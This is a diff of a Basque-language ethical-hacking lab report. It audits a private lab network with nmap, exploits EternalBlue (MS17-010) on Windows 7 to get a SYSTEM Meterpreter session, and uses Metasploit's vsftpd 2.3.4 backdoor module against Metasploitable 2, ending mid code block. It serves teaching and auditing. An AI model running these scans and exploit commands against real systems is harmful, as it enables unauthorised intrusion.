@@ -4,6 +4,8 @@ title: "Hacking etikoa"
 ---
 # HACK: IE2 - Makina Zaurgarriaren Prestaketa, Ustiapena eta Ahultasun Auditoria
 
+Dokumentu honetan **HACK: IE2** praktikarako prestatu dugun makina zaurgarriaren konfigurazio guztia, sare-isolamendua, aktibatutako zerbitzuak, Kali Linuxetik egindako erasoa eta sare lokaleko (LAN) zerbitzariei egindako **Kutxa Zuria (White Box)** ahultasun-auditoria eta pentesting probak pausoz pauso jasotzen dira.
+
 ---
 
 ## 1. Ingurunearen Laburpena eta Parametroak
@@ -56,46 +58,35 @@ Sare eta Partekatze Zentroan fitxategiak eta inprimagailuak partekatzeko aukera 
 ### 5. urratsa: Portuen eta zerbitzuen eskaneoa (`nmap -sV`)
 Kali Linuxetik (`192.168.56.10`) `nmap -sV -p 80,445 --script smb-vuln-ms17-010 192.168.56.30` exekutatu dugu. Bi portuak (`80/tcp` eta `445/tcp`) irekita daudela eta `ms17-010` ahultasuna daukala ikusten da:
 
-![4. captura - Nmap Zerbitzuen Eskaneoa](./img/HACKING2-2.png)
+![4. captura - Nmap Zerbitzuen Eskaneoa](./img/HACKING2-2_2.png)
 
 ### 6. urratsa: MS17-010 ahultasunaren egiaztapen zehatza
 `nmap -p 445 --script smb-vuln-ms17-010 192.168.56.30` komandoarekin ahultasunaren xehetasunak atera ditugu: `CVE-2017-0143` eta arrisku-maila altua (`Risk factor: HIGH`):
 
-![5. captura - Nmap MS17-010 Egiaztapena](./img/HACKING2-1.png)
+![5. captura - Nmap MS17-010 Egiaztapena](./img/HACKING2-1_2.png)
 
 ### 7. urratsa: Metasploit Framework abiarazi
 Ahultasuna baieztatuta, terminalean `msfconsole` komandoa exekutatu dugu Metasploit irekitzeko:
 
-![6. captura - Metasploit Hasiera](./img/HACKING2-3.png)
+![6. captura - Metasploit Hasiera](./img/HACKING2-3_2.png)
 
 ### 8. urratsa: EternalBlue exploit-a konfiguratu eta jaurti
 `exploit/windows/smb/ms17_010_eternalblue` modulua hautatu dugu, biktimaren (`RHOSTS 192.168.56.30`) eta erasotzailearen (`LHOST 192.168.56.10`) IPak jarri ditugu eta `exploit` exekutatu dugu:
 
-![7. captura - Metasploit Exploit Konfigurazioa](./img/HACKING2-4.png)
+![7. captura - Metasploit Exploit Konfigurazioa](./img/HACKING2-4_2.png)
 
 ### 9. urratsa: Sistemaren kontrol osoa (`Meterpreter`)
 Exploit-a ondo atera ondoren (`WIN`), **Meterpreter** saioa ireki zaigu. Barruan `getuid` eta `sysinfo` exekutatu ditugu, eta Windows 7 makinan pribilegio gorenekin (`NT AUTHORITY\SYSTEM`) sartu garela frogatu dugu:
 
-![8. captura - Meterpreter Saioa eta Kontrol Osoa](./img/HACKING2-5.png)
+![8. captura - Meterpreter Saioa eta Kontrol Osoa](./img/HACKING2-5_2.png)
 
 ---
 
-## 5. Nola Babestu Windows 7 Sistema (Defentsa Neurriak)
-
-Erasoa egin ondoren, ahultasun hauek ixteko hartu beharreko neurriak hauek izango lirateke:
-
-1. **Segurtasun-eguneraketak instalatu:** Microsoften **MS17-010** adabakia aplikatu SMBv1-eko akatsa konpontzeko.
-2. **SMBv1 protokoloa desgaitu:** Protokolo zaharra eta arriskutsua denez, desgaitu eta SMBv2 edo SMBv3 bakarrik erabili.
-3. **Windows Suebakia aktibatu:** Suebakia martxan jarri eta `445/TCP` portura kanpotik datozen konexioak blokeatu.
-4. **IIS errore-mezuak mugatu:** Errore-orri pertsonalizatuak jarri, erabiltzaileei zerbitzariaren bertsioa edo barne-karpeten bideak ez erakusteko.
-
----
-
-## 6. Ahultasun Auditoria (Kutxa Zuria / White Box)
+## 5. Ahultasun Auditoria (Kutxa Zuria / White Box)
 
 Atal honetan gure sare lokaleko (LAN) zerbitzariari (**Metasploitable 2**) eta prestatutako makina zaurgarriari (**Windows 7**) ahultasun-auditoria bat egin diegu, **Kutxa Zuria (White Box)** metodologiari jarraituz.
 
-### 6.1. 1. Fasea: Auditoretzaren helburuak eta mugak
+### 5.1. 1. Fasea: Auditoretzaren helburuak eta mugak
 
 #### Auditoretzaren helburuak
 * **Ikuspegi orokorra:** Sare lokalean dauden makinen segurtasun-egoera ebaluatzea, irekita dauden portuak, aktibo dauden zerbitzuak eta horien bertsio zaurgarriak identifikatuz.
@@ -112,7 +103,7 @@ Atal honetan gure sare lokaleko (LAN) zerbitzariari (**Metasploitable 2**) eta p
 
 ---
 
-### 6.2. 2. Fasea: Informazio bilketa (LAN osoko azterketa)
+### 5.2. 2. Fasea: Informazio bilketa (LAN osoko azterketa)
 
 Lehenik, `nmap -sn 192.168.56.0/24` komandoaren bidez sare lokalean aktibo dauden ekipo guztiak detektatu ditugu (3 ekipo guztira: `192.168.56.10`, `192.168.56.20` eta `192.168.56.30`):
 
@@ -130,7 +121,7 @@ Ondoren, `sudo nmap -sV -O 192.168.56.20 192.168.56.30` exekutatu dugu bi makine
 
 ---
 
-### 6.3. 3. Fasea: Larritasunaren araberako Analisia eta Sailkapena
+### 5.3. 3. Fasea: Larritasunaren araberako Analisia eta Sailkapena
 
 Informazioa bildu ondoren, `nmap -sV --script vuln 192.168.56.20 192.168.56.30` komandoa pasatu diegu bi makinei ahultasun ezagunak (CVEak) detektatzeko.
 
@@ -152,3 +143,37 @@ Informazioa bildu ondoren, `nmap -sV --script vuln 192.168.56.20 192.168.56.30` 
 | **ERTAINA** | Metasploitable 2 (`192.168.56.20`) | `Telnet` (23/TCP) / `VNC` (5900/TCP) | Zifratu gabeko protokoloak / Pasahitz ahulak | Sareko trafikoa testu lauan bidaltzen da (*sniffing* arriskua) eta sarbide-kredentzial ahulak dituzte. |
 | **ERTAINA** | Metasploitable 2 (`192.168.56.20`) | `SSL/TLS` (25/TCP) | **CVE-2014-3566** (*SSL POODLE*) eta *Anonymous Diffie-Hellman* | SSLv3 protokolo zaharkitua erabiltzen du, *Man-in-the-Middle (MitM)* erasoak ahalbidetuz. |
 | **BAXUA** | Windows 7 (`192.168.56.30`) | `IIS 7.5` (80/TCP) | Informazio-zabalkundea (*Information Disclosure*) | HTTP goiburuek (`Microsoft-IIS/7.5`) eta errore-mezuek zerbitzariaren bertsioa eta karpeta-bideak erakusten dituzte. |
+
+---
+
+## 6. Pentesting Auditoria: Ustiapena eta Post-ustiapena
+
+Atal honetan pentesting auditoria baten bi fase kritiko burutu ditugu bai prestatutako makina zaurgarrian (**Windows 7**) bai enpresako zerbitzarian (**Metasploitable 2**):
+
+* **Ustiapena (Exploitation):** Aurretik detektatutako ahultasun bat baliatzea sisteman baimenik gabe sartzeko edo urruneko kodea exekutatzeko.
+* **Post-ustiapena (Post-exploitation):** Behin sistemaren barruan sartuta egiten diren ekintzak dira; hala nola, lortutako pribilegioak egiaztatzea (`SYSTEM` edo `root`), informazio sentikorra edo pasahitzen hash-ak ateratzea, sistema aztertzea edo sareko beste ekipo batzuetara salto egitea.
+
+---
+
+### 6.1. Makina Zaurgarriaren Ustiapena eta Post-ustiapena (`Windows 7 - 192.168.56.30`)
+
+4. atalean ikusi bezala, **EternalBlue (`MS17-010`)** ahultasuna ustiatu genuen Metasploit bidez (`exploit/windows/smb/ms17_010_eternalblue`), **Meterpreter** saio bat lortuz (`HACKING2-4_2.jpg`).
+
+#### Post-ustiapen frogak (Windows 7)
+Behin makina barruan sartuta, post-ustiapen ekintzak burutu ditugu (`HACKING2-5_2.png`):
+1. **`getuid`:** Sistemaren kontrol osoa eta pribilegio gorenak (`NT AUTHORITY\SYSTEM`) lortu ditugula egiaztatu dugu.
+2. **`sysinfo`:** Biktimaren sistema eragilearen datuak, arkitektura (`x64`) eta domeinu/lan-taldea (`WORKGROUP`) atera ditugu, edozein sistemako fitxategi edo erabiltzaile-kontu atzitzeko gaitasuna frogatuz.
+
+---
+
+### 6.2. Enpresako Zerbitzariaren Ustiapena eta Post-ustiapena (`Metasploitable 2 - 192.168.56.20`)
+
+Ahultasun-auditorian `vsftpd 2.3.4` zerbitzuak atzeko ate kritiko bat (**CVE-2011-2523**) zuela detektatu genuen. Ahultasun hori ustiatu dugu Metasploit Framework erabiliz:
+
+#### Ustiapena (`exploit/unix/ftp/vsftpd_234_backdoor`)
+Kali Linuxetik ondorengo parametroak konfiguratu eta exploit-a jaurti dugu:
+```bash
+use exploit/unix/ftp/vsftpd_234_backdoor
+set RHOSTS 192.168.56.20
+set LHOST 192.168.56.10
+exploit
